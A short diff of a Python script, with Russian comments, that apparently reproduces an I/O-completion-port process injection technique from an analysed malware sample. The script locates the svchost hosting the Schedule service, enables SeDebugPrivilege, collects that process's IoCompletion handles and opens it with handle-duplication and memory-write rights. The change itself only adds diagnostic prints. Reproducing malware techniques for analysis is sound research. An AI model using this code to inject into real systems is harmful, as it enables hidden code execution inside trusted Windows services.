@@ -176,7 +176,10 @@ def find_svchost(service):
 # 1. Цель — svchost службы Schedule, как в разобранном образце.
 pid = find_svchost("Schedule")
 if not pid:
+    print("FAILED: svchost hosting Schedule not found (run as administrator)")
     sys.exit(1)
+print("svchost Schedule PID:", pid)
+print("SeDebugPrivilege:", "OK" if enable_debug_privilege() else "FAILED")
 
 # 2. Узнаём тип IoCompletion и собираем порты цели.
 ti = type_index_of_own_port()
@@ -186,8 +189,6 @@ print("svchost IoCompletion ports:", [hex(h) for h in ports])
 # 3. 0x478 = QUERY_INFORMATION (0x400) | DUP_HANDLE (0x40) |
 #    VM_WRITE (0x20) | VM_READ (0x10) | VM_OPERATION (0x8).
 #    DUP_HANDLE нужен, чтобы продублировать хэндл чужого IOCP.
-print("svchost Schedule PID:", pid)
-print("SeDebugPrivilege:", "OK" if enable_debug_privilege() else "FAILED")
 hproc, st = nt_open(pid, 0x478)
 if not hproc:
     sys.exit(1)
